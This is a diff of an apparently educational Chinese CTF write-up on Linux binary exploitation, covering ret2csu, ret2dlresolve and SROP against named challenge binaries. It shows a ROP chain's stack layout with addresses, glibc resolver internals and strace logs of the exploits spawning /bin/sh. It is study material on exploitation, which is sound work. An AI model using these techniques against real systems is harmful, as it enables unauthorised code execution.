@@ -3,12 +3,12 @@
 
 <h2 id="s31">3.1 选题背景与赛题条件</h2>
 <p>基础题解决的是「有现成 system / 有 /bin/sh / 有 puts 可泄露」的舒适场景。现实题目往往三样都没有。
-本章选择两个互补方向：</p>
+本章选择三个互补方向：</p>
 <ul>
 <li><b>中级 ret2csu（HITCON level5）</b>：64 位下编译器生成的 <code>__libc_csu_init</code> 天然带有一段「万能 gadget」，可在没有
 <code>pop rdi/rsi/rdx</code> 时控制前三个参数，是 64 位 ROP 的通杀技巧。</li>
-<li><b>高级 ret2dlresolve（XDCTF 2015 pwn200）</b>：连 <code>write/puts</code> 都没有，无法泄露 libc，只能伪造 ELF 动态链接表，
-骗过 <code>_dl_runtime_resolve</code> 直接解析出 <code>system</code>。它把第 2 章的 PLT/GOT 机制推到极致。</li>
+<li><b>高级 ret2dlresolve（XDCTF 2015 pwn200）</b>：刻意不借助 <code>write</code> 泄露 libc，在完全不知目标环境 libc 版本的情况下伪造 ELF 动态链接表，
+骗过 <code>_dl_runtime_resolve</code> 直接单阶段解析出 <code>system</code>。它把第 2 章的 PLT/GOT 机制推到极致。</li>
 <li><b>高级 SROP（360 春秋杯 smallest）</b>：408 字节、没有任何库函数，只有 <code>read</code> + <code>syscall</code> + <code>ret</code>，
 利用 Linux 信号帧 <code>rt_sigreturn</code> 一次性控制全部寄存器，完全不依赖 libc 版本。</li>
 </ul>
@@ -16,7 +16,7 @@
 <table>
 <tr><th style="width:16%">题目</th><th style="width:8%">架构</th><th style="width:34%">保护</th><th>苛刻限制</th></tr>
 <tr><td>level5</td><td>x86-64</td><td>Partial RELRO / No Canary / NX / No PIE</td><td>只导入 write/read；无 <code>pop rdi/rsi/rdx</code>；read 长度 0x200</td></tr>
-<tr><td>pwn200 (partial relro)</td><td>i386</td><td>Partial RELRO / No Canary / NX / No PIE</td><td>无 system、无 /bin/sh、无输出函数；read 长度 0x100</td></tr>
+<tr><td>pwn200 (partial relro)</td><td>i386</td><td>Partial RELRO / No Canary / NX / No PIE</td><td>无 system、无 /bin/sh；假设不依赖 libc 版本单阶段利用；read 长度 0x100</td></tr>
 <tr><td>smallest</td><td>x86-64</td><td>No RELRO / No Canary / NX / No PIE</td><td>仅 6 条指令；无 libc；无任何可写数据段</td></tr>
 </table>
 
@@ -122,8 +122,8 @@ uid=1000(ghx) ... __PWNED__</pre>
 <div class="cap">图 3-4　ret2csu 实测成功（脚本：<code>exp_ret2csu.py</code>）</div>
 
 <h2 id="s34">3.4 高级：ret2dlresolve 与延迟绑定三表</h2>
-<p>pwn200 连 <code>write/puts</code> 都没有——没有输出就无法泄露 libc。但动态链接器本身就是一个「按名字找函数」的机器，
-我们可以<b>伪装成动态链接器</b>，让它替我们解析 <code>system</code>。</p>
+<p>虽然 pwn200 导入了 <code>write</code>，但若目标环境 libc 版本未知或无法二次泄露，传统 ret2libc 会失效。动态链接器本身就是一个「按名字找函数」的机器，
+我们可以<b>直接驱动动态链接器</b>，在不泄露任何地址的前提下单阶段解析出 <code>system</code>。</p>
 
 <p><b>延迟绑定的完整流程：</b></p>
 <ol>
@@ -172,13 +172,13 @@ struct.pack_into("&lt;IIIBBH", blob, fake_sym-WORK, st_name, 0, 0, 0x12, 0, 0)</
 再 <code>ret</code> 到 <code>plt0</code>：</p>
 
 <table class="stack">
-<tr><td class="addr"></td><td class="hl">read@plt (0x8048390)</td><td class="addr">main ret 目标</td></tr>
-<tr><td class="addr"></td><td class="hl2">pop4; ret (0x8048648)</td><td class="addr">read 的返回地址</td></tr>
-<tr><td class="addr"></td><td class="dim">0 / WORK / 0xB00 / 0</td><td class="addr">read 的参数 + 填充</td></tr>
-<tr><td class="addr"></td><td class="hl">plt0 (0x8048370)</td><td class="addr">pop4 后的 ret 目标</td></tr>
-<tr><td class="addr"></td><td class="hl2">reloc_index = 0x1de0</td><td class="addr">plt0 的栈顶参数</td></tr>
-<tr><td class="addr"></td><td class="dim">0xdeadbeef</td><td class="addr">system 的返回地址</td></tr>
-<tr><td class="addr"></td><td class="hl2">"/bin/sh" (0x804a300)</td><td class="addr">system 的参数 1</td></tr>
+<tr><td class="addr">buf+112</td><td class="hl">read@plt (0x8048390)</td><td class="addr">vuln ret 目标</td></tr>
+<tr><td class="addr">+4</td><td class="hl2">pop4; ret (0x8048648)</td><td class="addr">read 的返回地址</td></tr>
+<tr><td class="addr">+8..+20</td><td class="dim">0 / WORK / 0xB00 / 0</td><td class="addr">read 的 3 个参数 + 1 填充</td></tr>
+<tr><td class="addr">+24</td><td class="hl">plt0 (0x8048370)</td><td class="addr">pop4 后的 ret 目标</td></tr>
+<tr><td class="addr">+28</td><td class="hl2">reloc_index = 0x1de0</td><td class="addr">plt0 的栈顶参数</td></tr>
+<tr><td class="addr">+32</td><td class="dim">0xdeadbeef</td><td class="addr">system 的返回地址</td></tr>
+<tr><td class="addr">+36</td><td class="hl2">"/bin/sh" (0x804a300)</td><td class="addr">system 的参数 1</td></tr>
 </table>
 
 <p><b>GDB 验证：</b>在 <code>plt0</code> 下条件断点，栈顶正是 <code>0x1de0</code>，其后依次是假返回地址与 <code>/bin/sh</code>：</p>
@@ -192,7 +192,7 @@ esp  0xffffcbf8
 
 <h2 id="s36">3.6 现代 glibc 上的两个“坑”与绕过（How）</h2>
 <p>按 ctf-wiki 的经典脚本在 Ubuntu 24.04（glibc 2.39）上运行，会在 <code>_dl_fixup</code> 内部 SIGSEGV。
-这不是「脚本抄错」，而是 glibc 在 2.34 之后加入了<b>符号版本检查</b>。反汇编/源码逻辑如下：</p>
+这不是「脚本抄错」，而是 <code>_dl_fixup</code> 会通过 <code>DT_VERSYM</code> 读取 <code>versym[sym_index]</code> 做<b>符号版本检查</b>；在现代环境下越界读取非零内存并解引用即会崩溃。其源码逻辑如下：</p>
 <pre>if (l-&gt;l_info[VERSYMIDX(DT_VERSYM)]) {
     ElfW(Half) *vernum = D_PTR(l, l_info[VERSYMIDX(DT_VERSYM)]);
     ElfW(Half) ndx = vernum[ELFW(R_SYM)(reloc-&gt;r_info)] &amp; 0x7fff;   <span class="c">// 越界读！</span>
@@ -213,7 +213,7 @@ esp  0xffffcbf8
 assert struct.unpack("&lt;H", raw)[0] &amp; 0x7FFF == 0</pre>
 
 <p><b>第二个坑：栈布局。</b>直接把 plt0 放在 read 的返回地址上，resolver 会把 read 的 fd（0）当成 reloc_index，
-去解析第 0 号重定位（<code>setbuffer</code>），随后用错误的参数调用 <code>setbuffer</code> 崩溃。
+去解析第 0 号重定位（<code>setbuf</code>），随后用错误的参数调用 <code>setbuf</code> 崩溃。
 正确的做法是用 <code>pop4; ret</code> 清掉 read 的参数后再进入 plt0（见 3.5 的栈图）。</p>
 
 <div class="box green">
@@ -261,13 +261,13 @@ frame2 = SigreturnFrame(rax=SYS_execve, rdi=stack_addr+str_off, rsi=0, rdx=0,
 前一个 <code>read(0, rsp, 0x400)</code> 会把它们一起读走，帧整体错位（实测会得到 <code>execve("")</code> 的 ENOENT）。
 脚本用 0.25s 的步进间隔保证对齐。</p>
 
-<pre><span class="c"># strace 关键证据：两次 rt_sigreturn，第二次返回值 59 = SYS_execve</span>
-4182  rt_sigreturn({mask=[]})        = 0
-4182  read(0, "\260\0@\0...", 1024) = 328
-4182  read(0, "\276\0@\0...ccccccc", 1024) = 15
-4182  rt_sigreturn({mask=[]})        = 59
-4182  execve("/bin/sh", NULL, NULL)  = 0
-4183  execve("/usr/bin/id", ["id"], ...) = 0
+<pre><span class="c"># strace 关键证据（节选自 report/assets/strace_srop.txt）：两次 rt_sigreturn，第二次进入 execve</span>
+806   rt_sigreturn({mask=[]})           = 0
+806   &lt;... read resumed&gt;"\260\0@\0\0\0\0\0cccccccc..."..., 1024) = 328
+806   &lt;... read resumed&gt;"\276\0@\0\0\0\0\0ccccccc", 1024) = 15
+806   rt_sigreturn({mask=[]})           = 59
+806   execve("/bin/sh", NULL, NULL)     = 0
+809   execve("/usr/bin/id", ["id"], ...) = 0
 uid=1000(ghx) ... __PWNED__</pre>
 <div class="cap">图 3-6　SROP 实测：<code>rt_sigreturn=59</code> 后直接 <code>execve("/bin/sh")</code>，随后执行 id 成功</div>
 
@@ -293,20 +293,7 @@ uid=1000(ghx) ... __PWNED__</pre>
 <tr><td>适用场景</td><td>需要精细控制 / 无 pwntools 环境</td><td>快速验证 / 比赛抢时间</td></tr>
 </table>
 
-<h2 id="s39">3.9 实测验证</h2>
-<pre>$ python3 verify_all.py
-级别        题目                              耗时      结果
-basic     ret2text                          1.3s  PASS (OK)
-basic     ret2shellcode                     4.2s  PASS (OK)
-basic     ret2syscall                       1.2s  PASS (OK)
-basic     ret2libc1                         1.2s  PASS (OK)
-basic     ret2libc2 (pop ebx 平衡栈)            1.2s  PASS (OK)
-basic     ret2libc2 (栈槽复用)                  1.2s  PASS (OK)
-basic     ret2libc3 (GOT 泄露)                1.3s  PASS (OK)
-medium    ret2csu (level5)                  1.5s  PASS (OK)
-advanced  ret2dlresolve (手工)                 1.5s  PASS (OK)
-advanced  ret2dlresolve (pwntools)           1.5s  PASS (OK)
-advanced  SROP (smallest)                   2.4s  PASS (OK)
-------------------------------------------------------------------------------
-合计: 11/11 通过</pre>
-<div class="cap">图 3-7　一键回归：11 个 Exp 全部拿到 shell（连续 3 轮均 11/11）</div>
+<h2 id="s39">3.9 实测验证（全部 11 个 Exp 回归截图）</h2>
+<p>在 Ubuntu 24.04（WSL2，ASLR=2）下运行 <code>python3 verify_all.py</code>，基础 6 题（含 <code>ret2libc2</code> 双方案）、中级 <code>ret2csu</code>、高级 <code>ret2dlresolve</code>（手工 + 自动化）与 <code>SROP</code> 共 11 个利用脚本全部稳定通过并回显 <code>uid=</code> 与 <code>__PWNED__</code>：</p>
+<img class="shot" src="assets/screenshots/shot_verify_all.png" alt="verify_all.py 11/11 实测回归截图">
+<div class="cap">图 3-7　一键回归实机终端截图：11 个 Exp 全部通过（合计约 19 秒）</div>
